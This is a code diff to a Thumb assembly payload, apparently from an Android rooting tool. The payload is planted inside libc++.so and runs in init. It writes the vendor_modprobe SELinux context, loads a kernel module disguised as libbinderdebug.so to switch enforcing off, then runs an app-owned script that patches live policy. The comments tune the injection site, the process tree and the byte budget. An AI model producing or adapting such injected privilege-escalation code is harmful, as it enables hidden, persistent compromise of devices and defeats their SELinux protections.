@@ -11,6 +11,7 @@
  *   1. syscall numbers are a different table
  *        aarch64: clone 220 openat 56  write 64 execve 221 exit 93  getuid 174 gettid 178
  *        armv7  : clone 120 openat 322 write  4 execve  11 exit_group 248 getuid 199 gettid 224
+ *                 (plus fork 2 and wait4 114, which armv7 has and aarch64 does not)
  *   2. clone() argument order is not the same
  *        aarch64: (flags, newsp, parent_tid, child_tid, tls)
  *        armv7  : (flags, newsp, parent_tid, tls, child_tid)   <-- ctid and tls swapped
@@ -21,14 +22,27 @@
  *   4. the displaced instructions are Thumb: `push {r4, lr}; mov r4, r0` (4 bytes),
  *      not `stp x29, x30, [sp, #-32]!`.
  *
- * What it does (same contract as upstream, minus the two forks):
- *   gate  uid == 0 && tid == 1        (only init's main thread)
- *   mutex openat("/dev/df", O_CREAT|O_EXCL|O_CLOEXEC) -- also the "payload ran" beacon
- *   fork  (clone(SIGCHLD,0,0,0,0), armv7 order)
- *   child openat("/proc/self/attr/exec"), write("u:r:vendor_modprobe:s0")
- *         execve("/vendor/bin/insmod", {insmod, ko, NULL}, NULL)
- *   parent / gate-fail: restore registers, run the two displaced instructions,
- *         b.w back to sentry+4
+ * Process tree (this shape is forced, not stylistic):
+ *
+ *   init main thread ──clone──▶ C1 ──fork──▶ C2 ──execcon──▶ insmod
+ *          │                    │
+ *          └─ returns to        └─ wait4(C2) ─▶ execve(handoff script)
+ *             sentry+4
+ *
+ *   * init must come back IMMEDIATELY; blocking pid 1's main thread on an exec
+ *     would stall every property/socket handler in the system.
+ *   * insmod has to run while enforcing is still 1 (module_load is only granted
+ *     to vendor_modprobe), so it needs its own process to carry the exec
+ *     transition.
+ *   * the handoff script needs enforcing to be 0 (it is app_data_file, and it
+ *     has to patch live policy), which is only true after insmod's module has
+ *     initialised.  Hence C1 waits for C2 to exit before exec'ing it.
+ *
+ * Gate: getpid() == 1.  gettid() == 1 is NOT equivalent -- every process's main
+ * thread has tid 1, so ueventd (uid 0, main thread tid 1) would take the mutex
+ * and then fail the domain transition, after which init could never get in.
+ *
+ * The /dev/df mutex is both the one-shot guard and the "the payload ran" beacon.
  *
  * No libc, no relocations, no literal pool: everything is adr + immediate.
  */
@@ -39,17 +53,23 @@
     .text
 
     .set SYS_exit_group, 248
+    .set CTX_LEN,        22
     .set SYS_execve,     11
     .set SYS_write,      4
     .set SYS_openat,     322
     .set SYS_clone,      120
-    .set SYS_getuid,     199
-    .set SYS_gettid,     224
+    .set SYS_getpid,     20
+    .set SYS_fork,       2
+    .set SYS_wait4,      114
 
-    /* file offsets 0x430b8 (payload) and 0x432c0/0x432c4 (sentry) live in the
-       same page of libc++.so and the same LOAD segment, so the relative
-       distance in vaddr space equals the relative distance on disk. */
-    .set PAYLOAD_VADDR,  0x44370
+    /* Landing site: basic_istream<wchar_t>::getline(wchar_t*, int, wchar_t),
+       symbol 0x43891 -> entry 0x43890 (bit0 is the Thumb marker), 320 bytes.
+       seekg's 220 bytes are not enough for the fork/wait/exec shape above.
+       Both sites are pure-wide-char istream members, i.e. the same "nothing on
+       Android streams wchar_t" argument that seekg was chosen on -- and the
+       previous choice of a NON-wchar function (operator<<(bool)) is exactly what
+       produced SIGSEGV at fault addr 0x1 on 2026-11-05 19:57. */
+    .set PAYLOAD_VADDR,  0x43890
     .set BACK_VADDR,     0x442c4
     .set BACK_OFF,       BACK_VADDR - PAYLOAD_VADDR
 
@@ -59,20 +79,17 @@
 payload_start:
     push    {r0, r1, r2, r3, r4, r7}
 
-    movs    r7, #SYS_getuid
-    svc     #0
-    cbnz    r0, restore
-
-    movs    r7, #SYS_gettid
+    movs    r7, #SYS_getpid
     svc     #0
     cmp     r0, #1
     bne     restore
 
-    /* one-shot mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0) */
+    /* one-shot mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL, 0) */
     mvn     r0, #99                 /* -100 = AT_FDCWD */
     adr     r1, s_mutex
-    movs    r2, #0xc0
-    movt    r2, #8                  /* 0x800c0 */
+    movs    r2, #0xc0               /* O_CREAT|O_EXCL; O_CLOEXEC dropped to save
+                                       4 bytes, the fd leaks into insmod which
+                                       exits immediately anyway */
     movs    r3, #0
     movs    r7, #0xa1
     lsls    r7, r7, #1              /* 322 = openat */
@@ -80,7 +97,7 @@ payload_start:
     cmp     r0, #0
     blt     restore
 
-    /* fork: clone(SIGCHLD, 0, 0, 0, 0) -- armv7 order */
+    /* C1 = clone(SIGCHLD, 0, 0, 0, 0) -- armv7 order */
     movs    r0, #17                 /* SIGCHLD */
     movs    r1, #0
     movs    r2, #0
@@ -89,30 +106,56 @@ payload_start:
     movs    r7, #SYS_clone
     svc     #0
     cmp     r0, #0
-    beq     child
-    b       restore
+    bne     restore                 /* init's main thread: back to sentry+4 */
 
-child:
+C1:
+    /* C2 = fork().  One argument-free syscall instead of clone's five zeroed
+       registers: 8 bytes instead of 18, and the hole is exactly 320. */
+    movs    r7, #SYS_fork
+    svc     #0
+    cmp     r0, #0
+    beq     C2
+
+    /* C1: wait4(C2) -- the module finishes loading (enforcing -> 0) before
+       insmod returns, so this is the ordering barrier. */
+    movs    r1, #0
+    movs    r2, #0
+    movs    r3, #0
+    movs    r7, #SYS_wait4
+    svc     #0
+
+    /* execve(script, {script, NULL}, NULL) -- shebang makes this one string
+       instead of two ("/system/bin/sh" would be 14 more bytes).  envp = NULL is
+       accepted by the kernel; the script sets PATH itself because an empty
+       environment means an empty PATH. */
+    sub     sp, #8
+    adr     r0, s_script
+    str     r0, [sp]
+    movs    r1, #0
+    str     r1, [sp, #4]
+    mov     r1, sp
+    movs    r2, #0
+    movs    r7, #SYS_execve
+    svc     #0
+    movs    r7, #SYS_exit_group
+    svc     #0
+
+C2:
     /* openat(AT_FDCWD, "/proc/self/attr/exec", O_WRONLY) */
     mvn     r0, #99
     adr     r1, s_attr
-    movs    r2, #1
-    movs    r3, #0
+    movs    r2, #1                  /* O_WRONLY; mode is ignored without O_CREAT */
     movs    r7, #0xa1
     lsls    r7, r7, #1
     svc     #0
-    cmp     r0, #0
-    blt     die
-    mov     r4, r0
 
-    /* write(fd, "u:r:vendor_modprobe:s0", 23) */
-    mov     r0, r4
+    /* write(fd, "u:r:vendor_modprobe:s0", 22) -- r0 is already the fd */
     adr     r1, s_ctx
-    movs    r2, #(s_ctx_end - s_ctx)
+    movs    r2, #CTX_LEN
     movs    r7, #SYS_write
     svc     #0
 
-    /* execve("/vendor/bin/insmod", {"/vendor/bin/insmod", ko, NULL}, NULL) */
+    /* execve("/vendor/bin/insmod", {insmod, ko, NULL}, NULL) */
     sub     sp, #12
     adr     r0, s_insmod
     str     r0, [sp]
@@ -126,8 +169,6 @@ child:
     movs    r7, #SYS_execve
     svc     #0
 
-die:
-    movs    r0, #1
     movs    r7, #SYS_exit_group
     svc     #0
 
@@ -154,6 +195,9 @@ s_insmod:
     .balign 4
 s_ko:
     .asciz "/vendor/lib/libbinderdebug.so"
+    .balign 4
+s_script:
+    .asciz "/data/user_de/0/io.github.ghostlock.dace/files/dfh.sh"
     .balign 4
 payload_end:
 
